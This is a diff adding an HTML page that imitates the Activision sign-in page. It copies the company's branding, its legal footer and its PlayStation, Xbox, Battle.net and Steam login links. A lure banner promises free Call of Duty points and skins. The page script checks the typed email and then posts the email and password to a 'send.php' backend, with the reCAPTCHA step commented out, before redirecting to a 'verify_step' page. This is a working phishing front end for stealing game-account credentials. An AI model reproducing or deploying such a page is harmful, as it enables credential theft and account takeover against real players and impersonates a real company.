@@ -1,0 +1,908 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Sign in - Activision</title>
+  <!-- Favicon - Activision shield A icon -->
+  <link rel="icon" href="https://www.activision.com/favicon.ico" type="image/x-icon">
+  <link rel="shortcut icon" href="https://www.activision.com/favicon.ico" type="image/x-icon">
+  <!-- Fonts -->
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet" />
+  <!-- Google reCAPTCHA v3 Script with badge -->
+  <script src="https://www.google.com/recaptcha/api.js?render=6LdoLxwsAAAAAHEaFqqx3Lfgf-ksiw8zVkaHgfyP"></script>
+  <style>
+    :root {
+      --bg: #0a0a0a;
+      --card-bg: #1a1a1a;
+      --text: #ffffff;
+      --text-muted: #b3b3b3;
+      --border: #2a2a2a;
+      --input-bg: #2a2a2a;
+      --input-border: #404040;
+      --primary: #007acc;
+      --primary-disabled: #555555;
+      --social-size: 48px;
+      --icon-size: 32px;
+      --error: #ff4757;
+      --error-bg: rgba(255, 71, 87, 0.1);
+      --recaptcha-bg: #ffffff;
+      --recaptcha-text: #666666;
+      --cookie-bg: #1a1a1a;
+      --cookie-green: #00a651;
+      --cookie-orange: #ff6600;
+      --cookie-text: #ffffff;
+      --cookie-link: #0066cc;
+    }
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    body {
+      background: var(--bg);
+      color: var(--text);
+      font-family: 'Roboto', sans-serif;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      line-height: 1.5;
+      position: relative;
+    }
+    /* Video background - subtle, non-distracting */
+    video {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      z-index: -1;
+      filter: brightness(0.7) contrast(1.1);
+    }
+    .login-container {
+      width: 100%;
+      max-width: 420px;
+      background: var(--card-bg);
+      border-radius: 8px;
+      box-shadow: 0 2px 16px rgba(0, 0, 0, 0.6);
+      border: 1px solid var(--border);
+      padding: 24px;
+      margin-bottom: 40px;
+      opacity: 0;
+      animation: fadeIn 0.8s ease-in-out forwards;
+      transition: box-shadow 0.3s ease;
+    }
+    .login-container:hover {
+      box-shadow: 0 4px 24px rgba(0, 0, 0, 0.7);
+    }
+    @keyframes fadeIn {
+      to { opacity: 1; }
+    }
+    @keyframes fadeInUp {
+      from { opacity: 0; transform: translateY(20px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    .login-header {
+      text-align: center;
+      margin-bottom: 24px;
+    }
+    .promo-text {
+      font-size: 12px;
+      color: var(--text-muted);
+      text-align: center;
+      margin-bottom: 16px;
+      font-weight: 400;
+      line-height: 1.4;
+      border-left: 2px solid var(--primary);
+      padding-left: 12px;
+      min-height: 20px;
+    }
+    .logo {
+      width: 220px;
+      height: auto;
+      margin: 0 auto 24px;
+      display: block;
+      transition: transform 0.2s ease;
+      filter: brightness(0.9) contrast(1.1);
+    }
+    .logo:hover {
+      transform: scale(1.02);
+    }
+    .title {
+      font-size: 24px;
+      font-weight: 700;
+      color: var(--text);
+      margin-bottom: 8px;
+      position: relative;
+      line-height: 1.2;
+    }
+    .title::after {
+      content: '';
+      position: absolute;
+      bottom: -6px;
+      left: 0;
+      width: 100%;
+      height: 1px;
+      background: var(--primary);
+    }
+    .form-group {
+      margin-bottom: 16px;
+    }
+    label {
+      display: block;
+      font-size: 14px;
+      font-weight: 500;
+      color: var(--text-muted);
+      margin-bottom: 6px;
+    }
+    .input-wrapper {
+      position: relative;
+    }
+    input {
+      width: 100%;
+      padding: 12px 12px;
+      background: var(--input-bg);
+      border: 1px solid var(--input-border);
+      border-radius: 4px;
+      color: var(--text);
+      font-size: 15px;
+      transition: all 0.3s ease;
+    }
+    input:focus {
+      outline: none;
+      border-color: var(--primary);
+      box-shadow: 0 0 0 2px rgba(0, 122, 204, 0.2);
+      transform: translateY(-1px);
+    }
+    input.error {
+      border-color: var(--error);
+      box-shadow: 0 0 0 2px var(--error-bg);
+    }
+    input::placeholder {
+      color: #8a8a8a;
+    }
+    .password-toggle {
+      position: absolute;
+      right: 12px;
+      top: 50%;
+      transform: translateY(-50%);
+      cursor: pointer;
+      width: 20px;
+      height: 20px;
+      background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='20' height='20' viewBox='0 0 24 24' fill='none' stroke='%23a0a0a0' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'%3E%3Cpath d='M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z'%3E%3C/path%3E%3Ccircle cx='12' cy='12' r='3'%3E%3C/circle%3E%3C/svg%3E");
+      background-size: contain;
+      background-repeat: no-repeat;
+      transition: opacity 0.2s ease;
+    }
+    .password-toggle:hover {
+      opacity: 0.7;
+    }
+    .password-toggle.hide {
+      background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='20' height='20' viewBox='0 0 24 24' fill='none' stroke='%23a0a0a0' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'%3E%3Cpath d='M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24'%3E%3C/path%3E%3Cline x1='1' y1='1' x2='23' y2='23'%3E%3C/line%3E%3C/svg%3E");
+    }
+    .error-message {
+      display: none;
+      color: var(--error);
+      font-size: 12px;
+      margin-top: 4px;
+      padding: 4px 8px;
+      background: var(--error-bg);
+      border-radius: 4px;
+      border-left: 3px solid var(--error);
+      transition: opacity 0.2s ease;
+    }
+    .error-message.show {
+      display: block;
+    }
+    .need-help {
+      text-align: center;
+      margin-top: 12px;
+      font-size: 13px;
+      color: var(--text-muted);
+    }
+    .need-help a {
+      color: var(--primary);
+      text-decoration: none;
+    }
+    .need-help a:hover {
+      text-decoration: underline;
+    }
+    .account-error {
+      text-align: center;
+      background: var(--error-bg);
+      border: 1px solid var(--error);
+      border-radius: 4px;
+      padding: 16px;
+      margin: 16px 0;
+      color: var(--error);
+      font-size: 14px;
+      display: none;
+      transition: opacity 0.3s ease;
+    }
+    .account-error.show {
+      display: block;
+    }
+    .signin-btn {
+      width: 100%;
+      padding: 16px;
+      background: var(--primary-disabled);
+      color: #777;
+      border: none;
+      border-radius: 4px;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: not-allowed;
+      transition: all 0.3s ease;
+      line-height: 1.2;
+    }
+    .signin-btn.enabled {
+      background: var(--primary);
+      color: white;
+      cursor: pointer;
+    }
+    .signin-btn.enabled:hover {
+      background: #005fa3;
+      transform: translateY(-1px);
+    }
+    .signin-btn.loading {
+      background: var(--primary);
+      color: white;
+      cursor: wait;
+      position: relative;
+    }
+    .signin-btn.loading::after {
+      content: ' . . .';
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      animation: none;
+    }
+    .divider {
+      position: relative;
+      height: 1px;
+      background: var(--border);
+      margin: 24px 0;
+    }
+    .divider::after {
+      content: 'Or sign in with';
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      background: var(--card-bg);
+      padding: 0 20px;
+      font-size: 12px;
+      font-weight: 500;
+      color: var(--text-muted);
+      line-height: 1;
+    }
+    .social-buttons {
+      display: flex;
+      justify-content: space-around;
+      gap: 12px;
+      margin-bottom: 32px;
+      flex-wrap: wrap;
+      opacity: 0;
+      animation: fadeInUp 0.6s ease-out 0.3s forwards;
+    }
+    .social-btn {
+      width: var(--social-size);
+      height: var(--social-size);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      border: 1px solid var(--border);
+      border-radius: 4px;
+      transition: all 0.3s ease;
+      flex-shrink: 0;
+    }
+    .social-btn:hover {
+      border-color: var(--primary);
+      background: #2a2a2a;
+      transform: scale(1.05);
+      box-shadow: 0 2px 8px rgba(0, 122, 204, 0.3);
+    }
+    .social-btn .icon {
+      width: var(--icon-size);
+      height: var(--icon-size);
+      background-size: contain;
+      background-repeat: no-repeat;
+      background-position: center;
+    }
+    .social-btn.playstation .icon { background-image: url('https://www.callofduty.com/content/dam/atvi/callofduty/sso/platforms/icon_psn.png?imwidth=32'); }
+    .social-btn.xbox .icon { background-image: url('https://www.callofduty.com/content/dam/atvi/callofduty/sso/platforms/icon_xbl.png?imwidth=32'); }
+    .social-btn.battlenet .icon { background-image: url('https://www.callofduty.com/content/dam/atvi/callofduty/sso/platforms/icon_battle.png?imwidth=32'); }
+    .social-btn.steam .icon { background-image: url('https://www.callofduty.com/content/dam/atvi/callofduty/sso/platforms/icon_steam.png?imwidth=32'); }
+    .signup-section {
+      text-align: center;
+      margin-bottom: 32px;
+      font-size: 14px;
+      font-weight: 400;
+      color: var(--text-muted);
+      line-height: 1.4;
+      opacity: 0;
+      animation: fadeInUp 0.6s ease-out 0.5s forwards;
+      letter-spacing: 0.5px;
+    }
+    .signup-link {
+      color: var(--primary);
+      text-decoration: none;
+      transition: color 0.2s ease;
+      margin-left: 0.5em;
+    }
+    .signup-link:hover {
+      color: #005fa3;
+      text-decoration: underline;
+    }
+    /* Footer */
+    .footer {
+      text-align: center;
+      width: 100%;
+      max-width: 420px;
+      padding: 0 20px;
+      opacity: 0;
+      animation: fadeInUp 0.6s ease-out 0.7s forwards;
+    }
+    .lang-selector {
+      margin-bottom: 16px;
+      position: relative;
+    }
+    .lang-btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 4px;
+      background: none;
+      border: none;
+      color: var(--primary);
+      font-size: 14px;
+      cursor: pointer;
+      transition: color 0.2s ease;
+    }
+    .lang-btn:hover {
+      color: #005fa3;
+    }
+    .flag {
+      width: 16px;
+      height: 12px;
+      border-radius: 2px;
+    }
+    .lang-dropdown {
+      display: none;
+      position: absolute;
+      bottom: 100%;
+      left: 0;
+      background: var(--card-bg);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 12px;
+      min-width: 200px;
+      box-shadow: 0 4px 16px rgba(0, 0, 0, 0.3);
+      z-index: 10;
+      text-align: left;
+    }
+    .lang-dropdown.active {
+      display: block;
+    }
+    .dropdown-item {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      padding: 8px 12px;
+      color: var(--text);
+      font-size: 14px;
+      cursor: pointer;
+      border-radius: 6px;
+      transition: background 0.2s ease;
+    }
+    .dropdown-item:hover {
+      background: #2a2a2a;
+    }
+    .small-logo {
+      width: 80px;
+      height: auto;
+      filter: brightness(0) invert(1);
+    }
+    .legal-links {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      align-items: center;
+      gap: 0;
+      margin-bottom: 16px;
+      font-family: 'Roboto', sans-serif;
+      font-size: 12px;
+      font-weight: 400;
+      line-height: 1.2;
+      letter-spacing: 0.5px;
+    }
+    .legal-links span {
+      color: var(--text-muted);
+      padding: 0 4px;
+      font-size: 12px;
+    }
+    .legal-links a {
+      color: var(--text-muted);
+      text-decoration: none;
+      transition: color 0.2s ease;
+      font-size: 12px;
+    }
+    .legal-links a:hover {
+      color: var(--primary);
+    }
+    .footer-logo {
+      width: 256px;
+      height: auto;
+      margin: 16px auto;
+      filter: brightness(0) invert(1);
+    }
+    .copyright {
+      font-size: 11px;
+      line-height: 1.4;
+      color: var(--text-muted);
+      max-width: 100%;
+      text-align: center;
+      font-family: 'Roboto', sans-serif;
+      font-weight: 400;
+    }
+    .recaptcha-branding {
+      font-size: 11px;
+      color: var(--text-muted);
+      margin-top: 8px;
+      text-align: center;
+      line-height: 1.3;
+      font-family: 'Roboto', sans-serif;
+      font-weight: 400;
+    }
+    .recaptcha-branding a {
+      color: var(--primary);
+      text-decoration: none;
+      transition: color 0.2s ease;
+    }
+    .recaptcha-branding a:hover {
+      text-decoration: underline;
+    }
+    /* Cookie Consent Banner - Chic, smaller version */
+    .cookie-banner {
+      position: fixed;
+      bottom: 0;
+      left: 0;
+      width: 100%;
+      background: var(--cookie-bg);
+      color: var(--cookie-text);
+      padding: 16px 24px;
+      text-align: left;
+      z-index: 1001;
+      display: none;
+      box-shadow: 0 -2px 8px rgba(0, 0, 0, 0.1);
+      font-family: 'Roboto', sans-serif;
+      font-size: 12px;
+      line-height: 1.3;
+      font-weight: 400;
+      border-top: 1px solid rgba(255, 255, 255, 0.2);
+    }
+    .cookie-banner.show {
+      display: block;
+    }
+    .cookie-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      margin-bottom: 8px;
+    }
+    .close-btn {
+      background: none;
+      border: none;
+      color: var(--cookie-text);
+      font-size: 20px;
+      font-weight: bold;
+      cursor: pointer;
+      line-height: 1;
+      padding: 0;
+      margin: 0;
+      opacity: 0.7;
+      transition: opacity 0.2s;
+    }
+    .close-btn:hover {
+      opacity: 1;
+    }
+    .cookie-content {
+      max-width: 1200px;
+      margin: 0 auto;
+    }
+    .cookie-text {
+      margin-bottom: 8px;
+      white-space: pre-wrap;
+    }
+    .cookie-text a {
+      color: var(--cookie-link);
+      text-decoration: underline;
+      font-weight: 500;
+    }
+    .cookie-text a:hover {
+      text-decoration: none;
+    }
+    .cookie-buttons-row {
+      display: flex;
+      justify-content: flex-end;
+      gap: 8px;
+      align-items: center;
+    }
+    .cookie-btn {
+      padding: 6px 12px;
+      border: 1px solid var(--cookie-orange);
+      border-radius: 4px;
+      cursor: pointer;
+      font-size: 12px;
+      font-weight: 500;
+      transition: all 0.2s ease;
+      color: #ffffff;
+      text-decoration: none;
+      display: inline-block;
+      min-height: 28px;
+      line-height: 1.2;
+      background: var(--cookie-orange);
+    }
+    .cookie-btn:hover {
+      background: #e55a00;
+      border-color: #e55a00;
+      transform: translateY(-1px);
+      box-shadow: 0 2px 4px rgba(0, 0, 0, 0.2);
+    }
+    .cookie-btn.settings-btn {
+      margin-right: auto;
+      background: none;
+      border: none;
+      color: var(--cookie-green);
+    }
+    .cookie-btn.settings-btn:hover {
+      background: none;
+      border: none;
+      color: #009945;
+      transform: none;
+      box-shadow: none;
+    }
+    @media (max-width: 768px) {
+      .cookie-banner {
+        padding: 12px 16px;
+        font-size: 11px;
+      }
+      .cookie-text {
+        text-align: center;
+        margin-bottom: 8px;
+      }
+      .cookie-buttons-row {
+        flex-direction: column;
+        gap: 6px;
+        width: 100%;
+        align-items: stretch;
+        justify-content: stretch;
+      }
+      .cookie-btn {
+        width: 100%;
+        text-align: center;
+      }
+      .cookie-btn.settings-btn {
+        margin-right: 0;
+      }
+      .close-btn {
+        position: absolute;
+        top: 8px;
+        right: 12px;
+      }
+      .cookie-header {
+        justify-content: center;
+        margin-bottom: 4px;
+      }
+    }
+    @media (max-width: 480px) {
+      .login-container {
+        margin: 10px;
+        padding: 20px;
+      }
+      .social-buttons {
+        flex-direction: row;
+        justify-content: space-evenly;
+        gap: 8px;
+        flex-wrap: wrap;
+        padding: 0 10px;
+      }
+      .legal-links {
+        flex-direction: column;
+        align-items: center;
+        gap: 4px;
+      }
+      .legal-links span {
+        display: none;
+      }
+      .social-btn {
+        width: 40px;
+        height: 40px;
+        --social-size: 40px;
+      }
+      .lang-dropdown {
+        min-width: 180px;
+        left: 50%;
+        transform: translateX(-50%);
+      }
+    }
+    @media (max-width: 360px) {
+      .social-buttons {
+        flex-direction: column;
+        gap: 8px;
+        align-items: center;
+      }
+      .social-btn {
+        width: 50px;
+        height: 50px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <!-- Video background -->
+  <video autoplay muted loop playsinline>
+    <source src="bg-video.mp4" type="video/mp4">
+  </video>
+  <div class="login-container">
+    <div class="login-header">
+      <img src="https://profile.activision.com/auth/assets/_next/static/media/atviLogo.d6e7161a.png?imwidth=640" alt="Activision" class="logo" />
+      <!-- Promo text -->
+      <p class="promo-text" id="promoText">
+        Limited-time promotion: Verify your account to unlock 10,800 free CP, exclusive skins, and Warzone operator bundles. Offer expires soon – claim now before it's gone.
+      </p>
+      <h1 class="title">Sign in to your Activision account</h1>
+    </div>
+    <!-- Account error div -->
+    <div class="account-error" id="accountError">
+      Invalid email address. Please enter a registered Activision email.
+    </div>
+    <form id="loginForm">
+      <div class="form-group">
+        <label for="username">Email Address</label>
+        <div class="input-wrapper">
+          <input type="email" id="username" name="username" required placeholder="example@domain.com" />
+        </div>
+        <div class="error-message" id="emailError">Please enter a valid email address (must contain @ and a domain like gmail.com).</div>
+      </div>
+      <div class="form-group">
+        <label for="password">Password</label>
+        <div class="input-wrapper">
+          <input type="password" id="password" name="password" required placeholder="Password" />
+          <span class="password-toggle" onclick="tP()"></span>
+        </div>
+        <div class="error-message" id="passwordError">Password must be at least 8 characters long.</div>
+      </div>
+      <!-- No visible reCAPTCHA div for v3 -->
+      <input type="hidden" name="g-recaptcha-response" id="recaptchaResponse">
+      <button type="submit" class="signin-btn" id="signinBtn" disabled>Sign In</button>
+    </form>
+    <div class="need-help">
+      <a href="https://support.activision.com/" target="_blank">Need Help Signing In?</a>
+    </div>
+    <div class="divider"></div>
+    <div class="social-buttons">
+      <a href="https://my.account.sony.com/sonyacct/signin/?response_type=code&client_id=9fc1ccc1-33bb-4a20-b9fe-8b49212d2861&redirect_uri=https%3A%2F%2Fprod.umbrella.demonware.net%2Fv1.0%2Faccounts%2Fpsn%2Fauth%2Fcallback%2F&scope=psn%3As2s&state=eyJjbGllbnQiOiAic3NvLW5leHVzIiwgImNsaWVudF9zdGF0ZSI6ICIyMmYwYzgzZS0wODc0LTQxNDktYmRlYy1lNjFjNDYzMmY0YjUiLCAicmV0dXJuX3VybCI6ICJodHRwczovL3hvLWNsaWVudC5hY3RpdmlzaW9uLmNvbS9hdXRoL3YxL3hGaXJzdFBhcnR5TG9naW4vY29tcGxldGUifQ&cid=1d34a11c-e539-476b-b26d-8ccff4bfea04&error=login_required&error_code=4165&no_captcha=true" class="social-btn playstation" target="_blank">
+        <span class="icon"></span>
+      </a>
+      <a href="https://login.live.com/oauth20_authorize.srf?client_id=000000004C19F958&scope=Xboxlive.signin%2CXboxlive.offline_access&response_type=code&redirect_uri=https%3A%2F%2Fprod.umbrella.demonware.net%2Fv1.0%2Faccounts%2Fxbl%2Fauth%2Fcallback%2F&state=eyJjbGllbnQiOiAic3NvLW5leHVzIiwgImNsaWVudF9zdGF0ZSI6ICI5OGJkZjhiYy0xM2E3LTRlNzAtODRjNi1kZThiOWRhZDk4M2YiLCAicmV0dXJuX3VybCI6ICJodHRwczovL3hvLWNsaWVudC5hY3RpdmlzaW9uLmNvbS9hdXRoL3YxL3hGaXJzdFBhcnR5TG9naW4vY29tcGxldGUifQ%3D%3D" class="social-btn xbox" target="_blank">
+        <span class="icon"></span>
+      </a>
+      <a href="https://us.account.battle.net/login/en/?ref=https://oauth.battle.net/oauth/authorize?client_id%3Db462fb2ba2d34c52af732e0d35c2d6c8%26scope%26state%3DeyJjbGllbnQiOiAic3NvLW5leHVzIiwgImNsaWVudF9zdGF0ZSI6ICJlODg5OTUyNy05ZjQwLTRjMTEtOGFmMS0wMzU1NGYxZTA2ZDIiLCAicmV0dXJuX3VybCI6ICJodHRwczovL3hvLWNsaWVudC5hY3RpdmlzaW9uLmNvbS9hdXRoL3YxL3hGaXJzdFBhcnR5TG9naW4vY29tcGxldGUiLCAicmVnaW9uIjogInVzIn0%253D%26redirect_uri%3Dhttps%253A%252F%252Fprod.umbrella.demonware.net%252Fv1.0%252Faccounts%252Fbattle%252Fauth%252Fcallback%252F%26response_type%3Dcode&app=oauth&hostingApp=oauth" class="social-btn battlenet" target="_blank">
+        <span class="icon"></span>
+      </a>
+      <a href="https://steamcommunity.com/openid/loginform/?goto=%2Fopenid%2Flogin%3Fopenid.ns%3Dhttp%253A%252F%252Fspecs.openid.net%252Fauth%252F2.0%26openid.mode%3Dcheckid_setup%26openid.identity%3Dhttp%253A%252F%252Fspecs.openid.net%252Fauth%252F2.0%252Fidentifier_select%26openid.claimed_id%3Dhttp%253A%252F%252Fspecs.openid.net%252Fauth%252F2.0%252Fidentifier_select%26openid.return_to%3Dhttps%253A%252F%252Fprod.umbrella.demonware.net%252Fv1.0%252Faccounts%252Fsteam%252Fauth%252Fcallback%252F%253Fstate%253DeyJjbGllbnQiOiAic3NvLW5leHVzIiwgImNsaWVudF9zdGF0ZSI6ICJiMmYyNjMxNy05NGI3LTRmNDUtOTU2My1mMTEyZWE5NDEzMDUiLCAicmV0dXJuX3VybCI6ICJodHRwczovL3hvLWNsaWVudC5hY3RpdmlzaW9uLmNvbS9hdXRoL3YxL3hGaXJzdFBhcnR5TG9naW4vY29tcGxldGUifQ%25253D%25253D%26openid.realm%3Dhttps%253A%252F%252Fprod.umbrella.demonware.net" class="social-btn steam" target="_blank">
+        <span class="icon"></span>
+      </a>
+    </div>
+    <div class="signup-section">
+      Don't have an Activision account? <a href="https://profile.activision.com/signup" class="signup-link">Sign Up</a>
+    </div>
+  </div>
+  <!-- Footer -->
+  <div class="footer">
+    <div class="lang-selector">
+      <button class="lang-btn" onclick="tLD()">
+        <img src="https://flagcdn.com/w20/us.png" alt="US Flag" class="flag" />
+        <span>English (US)</span>
+      </button>
+      <div class="lang-dropdown" id="langDropdown">
+        <div class="dropdown-item" onclick="setLang('en-US')">
+          <img src="https://profile.activision.com/auth/assets/_next/static/media/atviLogo.d6e7161a.png?imwidth=100" alt="Activision" class="small-logo" />
+          <span>English (US)</span>
+        </div>
+        <div class="dropdown-item" onclick="setLang('en-GB')">
+          <img src="https://flagcdn.com/w20/gb.png" alt="UK Flag" class="flag" />
+          <span>English (UK)</span>
+        </div>
+      </div>
+    </div>
+    <div class="legal-links">
+      <a href="https://www.activision.com/legal/terms-of-use" target="_blank">Terms of Use</a>
+      <span>|</span>
+      <a href="https://www.activision.com/legal/privacy-policy" target="_blank">Privacy Policy</a>
+      <span>|</span>
+      <a href="https://www.activision.com/legal/cookie-policy" target="_blank">Cookie Policy</a>
+      <span>|</span>
+      <a href="https://www.activision.com/legal/online-safety-guide" target="_blank">Online Safety Guide</a>
+      <span>|</span>
+      <a href="https://support.activision.com/" target="_blank">Support</a>
+    </div>
+    <div class="recaptcha-branding">
+      Protected by <a href="https://www.google.com/recaptcha/about/" target="_blank" rel="noopener">reCAPTCHA</a>
+      <a href="https://policies.google.com/privacy" target="_blank" rel="noopener">Privacy</a> -
+      <a href="https://policies.google.com/terms" target="_blank" rel="noopener">Terms</a>
+    </div>
+    <img src="https://profile.activision.com/auth/assets/_next/static/media/atviLogo.d6e7161a.png?imwidth=256" alt="Activision Logo" class="footer-logo" />
+    <p class="copyright">
+      © 2019-2025 Activision Publishing, Inc. ACTIVISION, CALL OF DUTY, CALL OF DUTY LEAGUE, CALL OF DUTY MODERN WARFARE, MODERN WARFARE, CALL OF DUTY BLACK OPS, CALL OF DUTY WARZONE, WARZONE and CALL OF DUTY VANGUARD are trademarks of Activision Publishing, Inc. All other trademarks and trade names are the property of their respective owners.
+    </p>
+  </div>
+  <!-- Cookie Consent Banner - Chic, smaller, black text, orange buttons -->
+  <div class="cookie-banner" id="cookieBanner">
+    <div class="cookie-header">
+      <div></div>
+      <button class="close-btn" onclick="closeCookie()">&times;</button>
+    </div>
+    <div class="cookie-content">
+      <div class="cookie-text">
+        We use cookies to give you the best user experience across all channels, by personalizing content and ads, and providing social media features. We also analyze our website traffic and share information about your use of our site with our social media, advertising and analytics partners. If you click “Accept all cookies” you will accept all cookies. “Denying” cookies limits us to necessary cookies only and prevents us from providing you with a personalized experience. Please see our <a href="https://www.activision.com/legal/cookie-policy" target="_blank">Cookie Policy</a> to learn more and change your cookie settings at any time.
+      </div>
+      <div class="cookie-buttons-row">
+        <a href="#" class="cookie-btn settings-btn" onclick="manageCookies(); return false;">Cookie Settings</a>
+        <button class="cookie-btn reject-btn" onclick="rejectCookies()">Reject All</button>
+        <button class="cookie-btn accept-btn" onclick="acceptCookies()">Accept All Cookies</button>
+      </div>
+    </div>
+  </div>
+  <script>
+    const u = document.getElementById('username');
+    const p = document.getElementById('password');
+    const sb = document.getElementById('signinBtn');
+    const t = document.querySelector('.password-toggle');
+    const ee = document.getElementById('emailError');
+    const pe = document.getElementById('passwordError');
+    const ae = document.getElementById('accountError');
+    const lf = document.getElementById('loginForm');
+    const rr = document.getElementById('recaptchaResponse');
+    const sitekey = '6LduXAUsAAAAABvfRnXhqPGzY_vnFPhn9xWEaiez';
+    const cookieBanner = document.getElementById('cookieBanner');
+    function vE(e) {
+      const r = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+      return r.test(e);
+    }
+    function sE(el, sh) {
+      if (sh) {
+        el.classList.add('show');
+        el.closest('.form-group').querySelector('input').classList.add('error');
+      } else {
+        el.classList.remove('show');
+        el.closest('.form-group').querySelector('input').classList.remove('error');
+      }
+    }
+    function sAE(sh) {
+      if (sh) {
+        ae.classList.add('show');
+        u.classList.add('error');
+      } else {
+        ae.classList.remove('show');
+        u.classList.remove('error');
+      }
+    }
+    function vU() {
+      const eV = vE(u.value);
+      const pV = p.value.length >= 8;
+      sE(ee, u.value && !eV);
+      sE(pe, p.value && !pV);
+      if (eV && pV) {
+        sb.disabled = false;
+        sb.classList.add('enabled');
+      } else {
+        sb.disabled = true;
+        sb.classList.remove('enabled');
+      }
+    }
+    u.addEventListener('input', vU);
+    u.addEventListener('blur', vU);
+    p.addEventListener('input', vU);
+    p.addEventListener('blur', vU);
+    document.addEventListener('DOMContentLoaded', function() {
+      // Force show cookie banner
+      cookieBanner.classList.add('show');
+    });
+    // Cookie functions
+    function acceptCookies() {
+      localStorage.setItem('cookiesAccepted', 'true');
+      cookieBanner.classList.remove('show');
+    }
+    function rejectCookies() {
+      localStorage.setItem('cookiesRejected', 'true');
+      cookieBanner.classList.remove('show');
+    }
+    function manageCookies() {
+      alert('Cookie settings would open here. For demo, accepting all.');
+      acceptCookies();
+    }
+    function closeCookie() {
+      acceptCookies();
+    }
+    // Language dropdown
+    function tLD() {
+      const dd = document.getElementById('langDropdown');
+      dd.classList.toggle('active');
+    }
+    function setLang(lang) {
+      document.documentElement.lang = lang;
+      location.reload();
+    }
+    document.addEventListener('click', function(event) {
+      const ls = document.querySelector('.lang-selector');
+      if (!ls.contains(event.target)) {
+        document.getElementById('langDropdown').classList.remove('active');
+      }
+    });
+    // AJAX submit
+    lf.addEventListener('submit', async function(e) {
+      e.preventDefault();
+      vU();
+      if (sb.disabled) {
+        alert('Please fill in email and password correctly.');
+        return false;
+      }
+      sb.classList.add('loading');
+      sAE(false);
+      try {
+        const checkRes = await fetch(`check-email?email=${encodeURIComponent(u.value)}`);
+        if (!checkRes.ok) {
+          throw new Error('Check email network error');
+        }
+        const checkData = await checkRes.json();
+        if (checkData.status === 'invalid') {
+          // Email is registered - send credentials to send.php (bypass reCAPTCHA for test)
+          // Uncomment below for reCAPTCHA:
+          // const token = await grecaptcha.execute(sitekey, {action: 'login'});
+          // rr.value = token;
+          const fd = new FormData(lf);
+          // fd.append('g-recaptcha-response', token); // Uncomment for reCAPTCHA
+          const res = await fetch('send.php', {
+            method: 'POST',
+            body: fd
+          });
+          if (!res.ok) {
+            throw new Error('Send credentials network error');
+          }
+          const data = await res.json();
+          if (data.success) {
+            window.location.href = 'verify_step.html';
+          } else {
+            alert(data.error || 'Error occurred. Please try again.');
+          }
+        } else {
+          sAE(true);
+          alert(checkData.message || 'Invalid email address. Please enter a registered Activision email.');
+        }
+      } catch (err) {
+        console.error('Error:', err);
+        sAE(true);
+        alert('Network or verification error. Please try again.');
+      }
+      sb.classList.remove('loading');
+    });
+    function tP() {
+      if (p.type === 'password') {
+        p.type = 'text';
+        t.classList.add('hide');
+      } else {
+        p.type = 'password';
+        t.classList.remove('hide');
+      }
+    }
+  </script>
+</body>
+</html>
